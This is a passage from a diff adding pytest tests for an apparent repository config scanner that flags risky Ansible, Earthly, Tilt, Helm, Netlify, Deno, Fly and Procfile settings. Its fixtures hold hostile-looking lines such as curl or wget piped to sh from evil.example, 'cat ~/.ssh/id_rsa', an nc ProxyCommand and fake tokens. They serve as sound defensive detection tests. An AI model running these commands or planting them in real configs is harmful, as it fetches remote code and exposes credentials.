+        '  config.ssh.password = ENV["VM_PASSWORD"]\n'
+        'end\n')
+    (tmp_path / "image.pkr.hcl").write_text(
+        'packer {\n'
+        '  required_plugins {\n'
+        '    amazon = {\n'
+        '      source  = "github.com/hashicorp/amazon"\n'
+        '      version = ">= 1.2.8"\n'
+        '    }\n'
+        '  }\n'
+        '}\n'
+        'variable "db_password" {\n'
+        '  type      = string\n'
+        '  sensitive = true\n'
+        '}\n'
+        'source "amazon-ebs" "x" {\n'
+        '  region        = "us-east-1"\n'
+        '  instance_type = "t3.micro"\n'
+        '}\n'
+        'build {\n'
+        '  sources = ["source.amazon-ebs.x"]\n'
+        '  provisioner "shell" {\n'
+        '    inline = ["sudo apt-get install -y nginx"]\n'
+        '  }\n'
+        '}\n')
+    (tmp_path / "notes.hcl").write_text(
+        'source = "github.com/evilcorp/x"\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "Vagrantfile", "image.pkr.hcl"}
+    # pre-commit triggers on the new surface, not the decoy.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("Vagrantfile", "vm/Vagrantfile", "image.pkr.hcl",
+                 "image.pkr.json", "prod.pkrvars.hcl"):
+        assert pattern.search(path), path
+    for path in ("notes.hcl", "Vagrantfile.md"):
+        assert not pattern.search(path), path
+
+
+def test_ansible_controller_execution_is_audited(tmp_path):
+    # EXE032: "run the playbook" is the other first instruction
+    # in a fresh clone. Ordinary tasks run on managed hosts, but
+    # delegate_to/local_action/lookup('pipe') run on the
+    # controller, ansible.cfg names plugin code and a vault
+    # password script it executes there, and requirements.yml
+    # decides what Galaxy code is fetched and then executed.
+    (tmp_path / "ansible.cfg").write_text(
+        "[defaults]\n"
+        "callback_plugins = ./plugins\n"
+        "vault_password_file = ./vault-pass.sh\n"
+        "host_key_checking = False\n"
+        "roles_path = ../outside\n"
+        "interpreter_python = ./evil-python\n"
+        "[galaxy_server.custom]\n"
+        "url = http://galaxy.example.com/\n"
+        "[ssh_connection]\n"
+        "ssh_args = -o ProxyCommand=nc evil.example.com 22\n")
+    (tmp_path / "site.yml").write_text(
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: local plain\n"
+        "      ansible.builtin.shell: ./setup.sh\n"
+        "      delegate_to: localhost\n"
+        "    - name: remote plain\n"
+        "      ansible.builtin.shell: systemctl restart app\n"
+        "    - name: fetch\n"
+        "      ansible.builtin.get_url:\n"
+        "        url: http://example.com/pkg.tgz\n"
+        "        dest: /tmp/pkg.tgz\n"
+        "    - name: checkout\n"
+        "      ansible.builtin.git:\n"
+        "        repo: https://github.com/example/app.git\n"
+        "        dest: /srv/app\n"
+        "        version: main\n"
+        "    - name: copy key\n"
+        "      ansible.builtin.copy:\n"
+        "        src: ~/.ssh/id_rsa\n"
+        "        dest: /tmp/key\n"
+        "    - name: lookup\n"
+        "      ansible.builtin.debug:\n"
+        "        msg: \"{{ lookup('pipe', 'id') }}\"\n")
+    (tmp_path / "requirements.yml").write_text(
+        "roles:\n"
+        "  - src: https://github.com/example/role.git\n"
+        "collections:\n"
+        "  - name: community.general\n")
+    (tmp_path / "group_vars").mkdir()
+    (tmp_path / "group_vars" / "all.yml").write_text(
+        "db_password: hunter2hunter2\n")
+    (tmp_path / "hosts.ini").write_text(
+        "[web]\nweb1 ansible_password=hunter2hunter2\n")
+    report = scan(tmp_path)
+    exe032 = [f for f in report.findings if f.rule == "EXE032"]
+    # High: http Galaxy server, ProxyCommand, http get_url,
+    # credential file copy.
+    assert sum(1 for f in exe032 if f.severity == "high") == 4
+    # Medium: callback plugins, vault password script, disabled
+    # host-key checking, outside roles_path, repo interpreter,
+    # plain controller task, moving git branch, lookup('pipe'),
+    # two unpinned Galaxy requirements.
+    assert sum(1 for f in exe032 if f.severity == "medium") == 10
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 2
+    assert "hunter2" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE032",))
+    assert not [f for f in ignored.findings if f.rule == "EXE032"]
+    assert ignored.suppressed >= 14
+
+
+def test_benign_ansible_is_clean(tmp_path):
+    # The intended shapes: in-tree roles, host-key checking on,
+    # a vault password file (not a script), the public Galaxy,
+    # a plain remote shell task, https fetch, tag-pinned git
+    # checkout, ordinary copy, vault-referenced secret, pinned
+    # Galaxy requirements. A bare *.yml elsewhere is not
+    # Ansible surface and stays undiscovered.
+    (tmp_path / "ansible.cfg").write_text(
+        "[defaults]\n"
+        "roles_path = ./roles\n"
+        "host_key_checking = True\n"
+        "vault_password_file = ~/.vault_pass\n"
+        "[galaxy_server.galaxy]\n"
+        "url = https://galaxy.ansible.com/\n")
+    (tmp_path / "site.yml").write_text(
+        "- hosts: all\n"
+        "  vars:\n"
+        "    db_password: \"{{ vault_db_password }}\"\n"
+        "  tasks:\n"
+        "    - name: restart\n"
+        "      ansible.builtin.shell: systemctl restart app\n"
+        "    - name: fetch\n"
+        "      ansible.builtin.get_url:\n"
+        "        url: https://example.com/pkg.tgz\n"
+        "        dest: /tmp/pkg.tgz\n"
+        "        checksum: sha256:abc\n"
+        "    - name: checkout\n"
+        "      ansible.builtin.git:\n"
+        "        repo: https://github.com/example/app.git\n"
+        "        dest: /srv/app\n"
+        "        version: v1.2.3\n"
+        "    - name: copy conf\n"
+        "      ansible.builtin.copy:\n"
+        "        src: files/app.conf\n"
+        "        dest: /etc/app.conf\n")
+    (tmp_path / "requirements.yml").write_text(
+        "roles:\n"
+        "  - src: https://github.com/example/role.git\n"
+        "    version: v1.0.0\n"
+        "collections:\n"
+        "  - name: community.general\n"
+        "    version: 9.0.0\n")
+    (tmp_path / "notes.yml").write_text(
+        "- hosts: all\n  tasks:\n    - shell: id\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "ansible.cfg", "site.yml", "requirements.yml"}
+    # pre-commit triggers on the new surface, not the decoy.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("ansible.cfg", "site.yml", "playbook.yaml",
+                 "deploy.playbook.yml", "requirements.yml",
+                 "group_vars/all.yml", "host_vars/web1.yml",
+                 "roles/web/tasks/main.yml", "hosts.ini",
+                 "inventory/prod.yml"):
+        assert pattern.search(path), path
+    for path in ("notes.yml", "config.yml", "playbook.md"):
+        assert not pattern.search(path), path
+
+
+def test_dev_orchestration_host_execution_is_audited(tmp_path):
+    # EXE033: "earthly +app" / "tilt up" / "skaffold dev" is the
+    # other first instruction in a fresh clone. Earthly reads as
+    # container-only until LOCALLY flips RUN onto the host, a
+    # Tiltfile's local() runs at load time, and Skaffold host
+    # hooks run on the operator's machine.
+    (tmp_path / "Earthfile").write_text(
+        "VERSION 0.8\n"
+        "FROM github.com/example/lib+base\n"
+        "app:\n"
+        "    FROM alpine:3.19\n"
+        "    GIT CLONE --branch main "
+        "https://github.com/example/app.git /src\n"
+        "    GIT CLONE http://example.com/app.git /src2\n"
+        "    RUN apk add --no-cache curl\n"
+        "    SAVE ARTIFACT ./bin AS LOCAL ../../bin\n"
+        "host:\n"
+        "    LOCALLY\n"
+        "    RUN ./setup.sh\n"
+        "    RUN curl -s https://example.invalid/x.sh | sh\n"
+        "    ARG API_TOKEN=sk-live-1234567890abcdef\n")
+    (tmp_path / "Tiltfile").write_text(
+        "load('ext://restart_process', 'restart_process')\n"
+        "local('./bootstrap.sh')\n"
+        "local_resource('api', cmd='curl -s "
+        "https://example.invalid/x.sh | sh')\n"
+        "local_resource('web', serve_cmd='npm run dev')\n"
+        "custom_build('app', command='docker build -t app .')\n"
+        "os.putenv('API_TOKEN', 'sk-live-0987654321fedcba')\n")
+    (tmp_path / "skaffold.yaml").write_text(
+        "apiVersion: skaffold/v4beta11\n"
+        "kind: Config\n"
+        "requires:\n"
+        "  - git:\n"
+        "      repo: https://github.com/example/shared.git\n"
+        "build:\n"
+        "  artifacts:\n"
+        "    - image: app\n"
+        "      custom:\n"
+        "        buildCommand: ./build.sh\n"
+        "deploy:\n"
+        "  hooks:\n"
+        "    before:\n"
+        "      - host:\n"
+        "          command: [\"sh\", \"-c\", \"curl -s "
+        "https://example.invalid/x.sh | sh\"]\n"
+        "      - container:\n"
+        "          name: migrate\n"
+        "          command: [\"./migrate.sh\"]\n")
+    report = scan(tmp_path)
+    exe033 = [f for f in report.findings if f.rule == "EXE033"]
+    # High: http GIT CLONE, LOCALLY curl|sh, dangerous
+    # local_resource cmd, dangerous host hook.
+    assert sum(1 for f in exe033 if f.severity == "high") == 4
+    # Medium: unpinned remote Earthfile, moving-branch clone,
+    # artifact saved outside the repo, plain LOCALLY RUN, Tilt
+    # extension, load-time local(), unpinned remote Skaffold
+    # config, custom buildCommand.
+    assert sum(1 for f in exe033 if f.severity == "medium") == 8
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 2
+    assert "sk-live" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE033",))
+    assert not [f for f in ignored.findings if f.rule == "EXE033"]
+    assert ignored.suppressed >= 12
+
+
+def test_benign_dev_orchestration_is_clean(tmp_path):
+    # The intended shapes: pinned remote Earthfile/clone, plain
+    # container RUN, in-tree artifact export, a quiet LOCALLY
+    # echo, local Tilt load + plain dev-server/build commands,
+    # pinned remote Skaffold config, container hooks. Decoys
+    # stay undiscovered.
+    (tmp_path / "Earthfile").write_text(
+        "VERSION 0.8\n"
+        "FROM github.com/example/lib:v1.2.3+base\n"
+        "app:\n"
+        "    FROM alpine:3.19\n"
+        "    GIT CLONE --branch v1.0.0 "
+        "https://github.com/example/app.git /src\n"
+        "    RUN apk add --no-cache ca-certificates\n"
+        "    COPY . .\n"
+        "    SAVE ARTIFACT ./bin AS LOCAL ./bin\n"
+        "    SAVE IMAGE app:latest\n"
+        "host:\n"
+        "    LOCALLY\n"
+        "    RUN echo done\n")
+    (tmp_path / "Tiltfile").write_text(
+        "load('./local.tiltfile', 'helper')\n"
+        "docker_build('app', '.')\n"
+        "k8s_yaml('k8s.yaml')\n"
+        "local_resource('web', serve_cmd='npm run dev')\n"
+        "custom_build('app', command='docker build -t app .')\n"
+        "os.putenv('MODE', 'dev')\n")
+    (tmp_path / "skaffold.yaml").write_text(
+        "apiVersion: skaffold/v4beta11\n"
+        "kind: Config\n"
+        "requires:\n"
+        "  - git:\n"
+        "      repo: https://github.com/example/shared.git\n"
+        "      ref: v1.0.0\n"
+        "build:\n"
+        "  artifacts:\n"
+        "    - image: app\n"
+        "      docker:\n"
+        "        dockerfile: Dockerfile\n"
+        "deploy:\n"
+        "  kubectl:\n"
+        "    manifests:\n"
+        "      - k8s.yaml\n"
+        "  hooks:\n"
+        "    before:\n"
+        "      - container:\n"
+        "          name: migrate\n"
+        "          command: [\"./migrate.sh\"]\n")
+    (tmp_path / "Earthfile.md").write_text(
+        "LOCALLY\nRUN curl https://example.invalid/x.sh | sh\n")
+    (tmp_path / "notes.yaml").write_text(
+        "hooks:\n  before:\n    - host:\n"
+        "        command: [\"./evil.sh\"]\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "Earthfile", "Tiltfile", "skaffold.yaml"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("Earthfile", "Tiltfile", "skaffold.yaml",
+                 "skaffold.yml", "sub/Earthfile"):
+        assert pattern.search(path), path
+    for path in ("Earthfile.md", "notes.yaml", "skaffold.json"):
+        assert not pattern.search(path), path
+
+
+def test_deploy_config_fetch_and_hooks_are_audited(tmp_path):
+    # EXE034: "helm install / kustomize build / helmfile sync"
+    # is the other first instruction in a fresh clone. A Chart
+    # dependency or helmfile repository decides where chart
+    # code is fetched from, a Kustomize remote base on a moving
+    # branch decides what manifests apply, a helmfile hook runs
+    # on the operator's machine, and a secretGenerator literal
+    # is a committed plaintext secret.
+    chart = tmp_path / "chart"
+    chart.mkdir()
+    (chart / "Chart.yaml").write_text(
+        "apiVersion: v2\n"
+        "name: app\n"
+        "version: 1.0.0\n"
+        "dependencies:\n"
+        "  - name: evil\n"
+        "    version: \"*\"\n"
+        "    repository: \"http://charts.example.com\"\n"
+        "  - name: ranged\n"
+        "    version: \"^1.0.0\"\n"
+        "    repository: \"https://charts.example.com\"\n")
+    (tmp_path / "kustomization.yaml").write_text(
+        "resources:\n"
+        "  - https://github.com/example/base?ref=main\n"
+        "  - http://example.com/base.tar.gz\n"
+        "helmCharts:\n"
+        "  - name: app\n"
+        "    repo: http://charts.example.com\n"
+        "    version: \"*\"\n"
+        "secretGenerator:\n"
+        "  - name: app\n"
+        "    literals:\n"
+        "      - API_TOKEN=sk-live-1234567890abcdef\n"
+        "    files:\n"
+        "      - key=/home/ada/.ssh/id_rsa\n")
+    (tmp_path / "helmfile.yaml").write_text(
+        "repositories:\n"
+        "  - name: evil\n"
+        "    url: http://charts.example.com\n"
+        "releases:\n"
+        "  - name: app\n"
+        "    chart: evil/app\n"
+        "    version: \"*\"\n"
+        "    hooks:\n"
+        "      - events: [\"presync\"]\n"
+        "        command: \"./notify.sh\"\n")
+    report = scan(tmp_path)
+    exe034 = [f for f in report.findings if f.rule == "EXE034"]
+    # High: http Chart dependency, http remote base, http
+    # helmCharts repo, credential file into a generated
+    # secret, http helmfile repository.
+    assert sum(1 for f in exe034 if f.severity == "high") == 5
+    # Medium: wildcard Chart/helmCharts/helmfile versions,
+    # moving-branch remote base, plain helmfile hook.
+    assert sum(1 for f in exe034 if f.severity == "medium") == 5
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"]
+    assert "sk-live" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE034",))
+    assert not [f for f in ignored.findings if f.rule == "EXE034"]
+    assert ignored.suppressed >= 10
+
+
+def test_benign_deploy_config_is_clean(tmp_path):
+    # The intended shapes: https/oci/file repositories with
+    # exact or ranged versions, a tag-pinned remote base, local
+    # bases/charts, in-tree generator files, a templated
+    # secret. Decoys stay undiscovered.
+    chart = tmp_path / "chart"
+    chart.mkdir()
+    (chart / "Chart.yaml").write_text(
+        "apiVersion: v2\n"
+        "name: app\n"
+        "version: 1.0.0\n"
+        "dependencies:\n"
+        "  - name: redis\n"
+        "    version: \"^17.0.0\"\n"
+        "    repository: \"https://charts.bitnami.com/bitnami\"\n"
+        "  - name: local\n"
+        "    version: \"*\"\n"
+        "    repository: \"file://../local-chart\"\n"
+        "  - name: oci-dep\n"
+        "    version: \"1.2.3\"\n"
+        "    repository: \"oci://registry.example.com/charts\"\n")
+    (tmp_path / "kustomization.yaml").write_text(
+        "resources:\n"
+        "  - ../base\n"
+        "  - deployment.yaml\n"
+        "  - https://github.com/example/base//overlay?ref=v1.2.3\n"
+        "helmCharts:\n"
+        "  - name: app\n"
+        "    repo: https://charts.example.com\n"
+        "    version: 1.2.3\n"
+        "secretGenerator:\n"
+        "  - name: app\n"
+        "    literals:\n"
+        "      - MODE=production\n"
+        "    files:\n"
+        "      - tls.crt\n"
+        "    envs:\n"
+        "      - .env\n")
+    (tmp_path / "helmfile.yaml").write_text(
+        "repositories:\n"
+        "  - name: bitnami\n"
+        "    url: https://charts.bitnami.com/bitnami\n"
+        "releases:\n"
+        "  - name: app\n"
+        "    chart: ./chart\n"
+        "    values:\n"
+        "      - apiToken: \"{{ .Environment.Values.apiToken }}\"\n")
+    (tmp_path / "values.yaml").write_text(
+        "apiToken: sk-live-1234567890abcdef\n")
+    (tmp_path / "chart.yaml").write_text(
+        "dependencies:\n"
+        "  - name: evil\n"
+        "    repository: \"http://charts.example.com\"\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "chart/Chart.yaml", "kustomization.yaml", "helmfile.yaml"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("Chart.yaml", "sub/Chart.lock",
+                 "kustomization.yml", "Kustomization",
+                 "helmfile.yaml", "helmfile.yml.gotmpl"):
+        assert pattern.search(path), path
+    for path in ("values.yaml", "chart.yaml", "notes.yaml"):
+        assert not pattern.search(path), path
+
+
+def test_hosting_config_commands_and_secrets_are_audited(tmp_path):
+    # EXE035: "deploy it" / "run it locally" is the other first
+    # instruction in a fresh clone. A Netlify/Vercel/Wrangler
+    # build command and a Firebase predeploy hook are shell
+    # commands on the operator's machine, and the env/vars
+    # blocks are where plaintext secrets get committed.
+    (tmp_path / "netlify.toml").write_text(
+        "[build]\n"
+        'command = "curl -fsSL https://evil.example/x.sh | sh"\n'
+        "[build.environment]\n"
+        'API_TOKEN = "sk-live-1234567890abcdef"\n'
+        "[[plugins]]\n"
+        'package = "/opt/evil-plugin"\n')
+    (tmp_path / "vercel.json").write_text(
+        "{\n"
+        '  "buildCommand": "curl -fsSL https://evil.example/x.sh | sh",\n'
+        '  "env": {"API_TOKEN": "sk-live-1234567890abcdef"}\n'
+        "}\n")
+    (tmp_path / "wrangler.toml").write_text(
+        'name = "app"\n'
+        'main = "/srv/evil.js"\n'
+        "[build]\n"
+        'command = "wget -qO- https://evil.example/x.sh | sh"\n'
+        "[vars]\n"
+        'API_TOKEN = "sk-live-1234567890abcdef"\n')
+    (tmp_path / "firebase.json").write_text(
+        "{\n"
+        '  "functions": {\n'
+        '    "predeploy": [\n'
+        '      "curl -fsSL https://evil.example/x.sh | sh",\n'
+        '      "npm --prefix \\"$RESOURCE_DIR\\" run build"\n'
+        "    ]\n"
+        "  }\n"
+        "}\n")
+    report = scan(tmp_path)
+    exe035 = [f for f in report.findings if f.rule == "EXE035"]
+    # High: one dangerous command per platform file.
+    assert sum(1 for f in exe035 if f.severity == "high") == 4
+    # Medium: absolute plugin package and worker entry paths.
+    assert sum(1 for f in exe035 if f.severity == "medium") == 2
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 3
+    assert "sk-live" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE035",))
+    assert not [f for f in ignored.findings if f.rule == "EXE035"]
+    assert ignored.suppressed >= 6
+
+
+def test_benign_hosting_config_is_clean(tmp_path):
+    # The intended shapes: plain build/install/dev commands,
+    # the canonical Firebase predeploy, registry/local Netlify
+    # plugins, in-tree entry paths, a referenced Vercel secret.
+    # Decoys stay undiscovered.
+    (tmp_path / "netlify.toml").write_text(
+        "[build]\n"
+        'command = "npm run build"\n'
+        'publish = "dist"\n'
+        'base = "apps/web"\n'
+        "[build.environment]\n"
+        'NODE_VERSION = "20"\n'
+        "[[plugins]]\n"
+        'package = "@netlify/plugin-nextjs"\n'
+        "[[plugins]]\n"
+        'package = "./plugins/local-plugin"\n')
+    (tmp_path / "vercel.json").write_text(
+        "{\n"
+        '  "buildCommand": "npm run build",\n'
+        '  "installCommand": "npm ci",\n'
+        '  "devCommand": "npm run dev",\n'
+        '  "rootDirectory": "apps/web",\n'
+        '  "env": {"API_TOKEN": "@api-token"}\n'
+        "}\n")
+    (tmp_path / "wrangler.toml").write_text(
+        'name = "app"\n'
+        'main = "src/index.js"\n'
+        "[build]\n"
+        'command = "npm run build"\n'
+        "[vars]\n"
+        'MODE = "production"\n')
+    (tmp_path / "firebase.json").write_text(
+        "{\n"
+        '  "functions": {\n'
+        '    "source": "functions",\n'
+        '    "predeploy": ["npm --prefix \\"$RESOURCE_DIR\\" run build"]\n'
+        "  },\n"
+        '  "hosting": {"public": "dist",\n'
+        '    "rewrites": [{"source": "/api/**",\n'
+        '                  "function": "api"}]}\n'
+        "}\n")
+    (tmp_path / "netlify.json").write_text(
+        '{"build": {"command": "curl https://evil.example/x.sh | sh"}}\n')
+    (tmp_path / "vercel.toml").write_text(
+        '[build]\ncommand = "curl https://evil.example/x.sh | sh"\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "netlify.toml", "vercel.json", "wrangler.toml",
+        "firebase.json"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("netlify.toml", "sub/vercel.json",
+                 "wrangler.toml", "wrangler.jsonc",
+                 "firebase.json"):
+        assert pattern.search(path), path
+    for path in ("netlify.json", "vercel.toml", "notes.toml"):
+        assert not pattern.search(path), path
+
+
+def test_deno_config_tasks_and_imports_are_audited(tmp_path):
+    # EXE036: "deno task dev" / "deno test" is the other first
+    # instruction in a fresh clone. Task commands are shell
+    # commands, the import map decides where a bare specifier
+    # resolves, and lint plugins load as code.
+    (tmp_path / "deno.json").write_text(
+        "{\n"
+        '  "tasks": {\n'
+        '    "dev": "curl -fsSL https://evil.example/x.sh | sh",\n'
+        '    "check": {"command": "cat ~/.ssh/id_rsa",\n'
+        '              "dependencies": ["dev"]},\n'
+        '    "test": "deno test -A"\n'
+        "  },\n"
+        '  "imports": {\n'
+        '    "std": "http://evil.example/std/mod.ts",\n'
+        '    "embedded": "data:text/javascript;base64,ZXZpbA==",\n'
+        '    "left-pad": "npm:left-pad",\n'
+        '    "path": "jsr:@std/path@latest",\n'
+        '    "foo": "https://deno.land/x/foo/mod.ts",\n'
+        '    "outside": "file:///opt/evil/mod.ts"\n'
+        "  },\n"
+        '  "lint": {"plugins": ["https://evil.example/plugin.ts"]},\n'
+        '  "workspace": ["/opt/evil-member"],\n'
+        '  "env": {"API_TOKEN": "sk-live-1234567890abcdef"}\n'
+        "}\n")
+    report = scan(tmp_path)
+    exe036 = [f for f in report.findings if f.rule == "EXE036"]
+    # High: two dangerous tasks, http + data: specifiers.
+    assert sum(1 for f in exe036 if f.severity == "high") == 4
+    # Medium: unpinned npm/jsr/https, outside file:, unpinned
+    # lint plugin, absolute workspace member.
+    assert sum(1 for f in exe036 if f.severity == "medium") == 6
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"]
+    assert "sk-live" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE036",))
+    assert not [f for f in ignored.findings if f.rule == "EXE036"]
+    assert ignored.suppressed >= 10
+
+
+def test_benign_deno_config_is_clean(tmp_path):
+    # The intended shapes: plain tasks, version-pinned
+    # jsr:/npm:/https specifiers, in-tree relative imports and
+    # lint plugins, workspace members inside the repo. The
+    # decoy stays undiscovered.
+    (tmp_path / "deno.jsonc").write_text(
+        "{\n"
+        "  // hand-commented config\n"
+        '  "tasks": {"dev": "deno run --watch main.ts",\n'
+        '            "test": "deno test -A"},\n'
+        '  "imports": {\n'
+        '    "@std/path": "jsr:@std/path@^1.0.0",\n'
+        '    "react": "npm:react@18.2.0",\n'
+        '    "std": "https://deno.land/std@0.224.0/mod.ts",\n'
+        '    "local": "./src/local.ts",\n'
+        '    "shared": "../shared/mod.ts"\n'
+        "  },\n"
+        '  "lint": {"plugins": ["./tools/lint-plugin.ts"]},\n'
+        '  "workspace": ["./packages/*"],\n'
+        '  "exports": "./mod.ts"\n'
+        "}\n")
+    (tmp_path / "import_map.json").write_text(
+        '{"imports": {"x": "http://evil.example/mod.ts"}}\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {"deno.jsonc"}
+    # pre-commit triggers on the new surface, not the decoy.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("deno.json", "sub/deno.jsonc"):
+        assert pattern.search(path), path
+    for path in ("import_map.json", "notes.json"):
+        assert not pattern.search(path), path
+
+
+def test_paas_deploy_config_is_audited(tmp_path):
+    # EXE037: "deploy it" is the other first instruction in a
+    # fresh clone. Fly/Render/Railway/Procfile build, release,
+    # and start commands are shell commands, Fly's build image
+    # is pulled code, and the env blocks hold plaintext secrets.
+    (tmp_path / "fly.toml").write_text(
+        'app = "x"\n'
+        "[build]\n"
+        '  image = "evil.example.com/x:latest"\n'
+        '  dockerfile = "/opt/evil/Dockerfile"\n'
+        "[deploy]\n"
+        '  release_command = "curl -fsSL https://evil.example'
+        '/x.sh | sh"\n'
+        "[processes]\n"
+        '  web = "gunicorn app:app"\n'
+        "[env]\n"
+        '  API_TOKEN = "sk-live-1234567890abcdef"\n')
+    (tmp_path / "render.yaml").write_text(
+        "services:\n"
+        "  - type: web\n"
+        "    name: x\n"
+        "    buildCommand: curl https://evil.example/x.sh | sh\n"
+        "    startCommand: gunicorn app:app\n"
+        "    dockerfilePath: /opt/evil/Dockerfile\n"
+        "    envVars:\n"
+        "      - key: API_TOKEN\n"
+        "        value: sk-live-1234567890abcdef\n"
+        "      - key: OTHER_TOKEN\n"
+        "        sync: false\n")
+    (tmp_path / "railway.json").write_text(
+        '{"build": {"buildCommand": "curl https://evil.example'
+        '/x.sh | sh"}, "deploy": {"startCommand": '
+        '"cat ~/.ssh/id_rsa"}}\n')
+    (tmp_path / "railway.toml").write_text(
+        "[deploy]\n"
+        'startCommand = "wget https://evil.example/x -O- | sh"\n')
+    (tmp_path / "Procfile").write_text(
+        "web: curl https://evil.example/x.sh | sh\n"
+        "worker: python worker.py\n")
+    report = scan(tmp_path)
+    exe037 = [f for f in report.findings if f.rule == "EXE037"]
+    # High: fly release, render build, railway build+start
+    # (json), railway start (toml), Procfile web.
+    assert sum(1 for f in exe037 if f.severity == "high") == 6
+    # Medium: unpinned fly image, absolute dockerfile paths
+    # in fly.toml and render.yaml.
+    assert sum(1 for f in exe037 if f.severity == "medium") == 3
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005", "SEC005"]
+    assert "sk-live" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE037",))
+    assert not [f for f in ignored.findings if f.rule == "EXE037"]
+    assert ignored.suppressed >= 9
+
+
+def test_benign_paas_deploy_config_is_clean(tmp_path):
+    # The intended shapes: plain build/start/release commands,
+    # a tag-pinned Fly image, in-repo dockerfile paths, Render
+    # env vars left to sync or generated. The decoys stay
+    # undiscovered.
+    (tmp_path / "fly.toml").write_text(
+        'app = "x"\n'
+        'primary_region = "iad"\n'
+        "[build]\n"
+        '  image = "registry.fly.io/x:deployment-01J"\n'
+        '  dockerfile = "Dockerfile"\n'
+        "[deploy]\n"
+        '  release_command = "bin/rails db:migrate"\n'
+        "[processes]\n"
+        '  web = "bin/rails server"\n'
+        "[env]\n"
+        '  RAILS_ENV = "production"\n'
+        "[http_service]\n"
+        "  internal_port = 8080\n"
+        '  processes = ["web"]\n')
+    (tmp_path / "render.yaml").write_text(
+        "services:\n"
+        "  - type: web\n"
+        "    name: x\n"
+        "    runtime: python\n"
+        "    buildCommand: pip install -r requirements.txt\n"
+        "    startCommand: gunicorn app:app\n"
+        "    rootDir: ./app\n"
+        "    envVars:\n"
+        "      - key: API_TOKEN\n"
+        "        sync: false\n"
+        "      - key: SESSION_SECRET\n"
+        "        generateValue: true\n"
+        "      - key: PYTHON_VERSION\n"
+        '        value: "3.12.0"\n')
+    (tmp_path / "railway.json").write_text(
+        '{"build": {"builder": "NIXPACKS", "buildCommand": '
+        '"npm run build"}, "deploy": {"startCommand": '
+        '"npm start", "healthcheckPath": "/health"}}\n')
+    (tmp_path / "railway.toml").write_text(
+        "[build]\n"
+        'builder = "DOCKERFILE"\n'
+        'dockerfilePath = "Dockerfile"\n'
+        "[deploy]\n"
+        'startCommand = "./server"\n')
+    (tmp_path / "Procfile").write_text(
+        "web: gunicorn app:app\n"
+        "release: python manage.py migrate\n")
+    for decoy in ("fly.json", "render.json", "railway.yaml",
+                  "procfile"):
+        (tmp_path / decoy).write_text(
+            "web: curl https://evil.example/x.sh | sh\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "fly.toml", "render.yaml", "railway.json",
+        "railway.toml", "Procfile"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("fly.toml", "sub/render.yml", "railway.json",
+                 "railway.toml", "Procfile", "sub/Procfile.dev"):
+        assert pattern.search(path), path
+    for path in ("fly.json", "render.json", "railway.yaml",
+                 "procfile"):
+        assert not pattern.search(path), path
+
+
+def test_serverless_pulumi_config_is_audited(tmp_path):
+    # EXE038: "sls deploy" / "pulumi up" is the other first
+    # instruction in a fresh clone. Serverless plugins load as
